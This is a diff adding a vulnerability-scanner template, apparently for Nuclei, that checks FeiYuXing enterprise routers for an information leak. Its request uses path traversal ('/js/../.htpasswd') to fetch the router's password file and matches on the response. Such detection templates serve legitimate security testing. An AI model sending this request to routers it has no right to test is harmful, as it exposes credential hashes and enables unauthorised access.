@@ -1,0 +1,22 @@
+id: feiyuxing-ent-router-infoleak
+info:
+  name: FeiYuXing Enterprise Router - Information Leakage
+  severity: high
+  tags:
+  - feiyuxing
+  - info-leak
+  - disclosure
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/js/../.htpasswd'
+  matchers-condition: or
+  matchers:
+  - type: dsl
+    dsl:
+    - status_code == 200
+    - contains(content_type, "text/plain")
+    - contains_all(body, "$", ":")
+    - contains(server, "Router Web")
+    condition: and
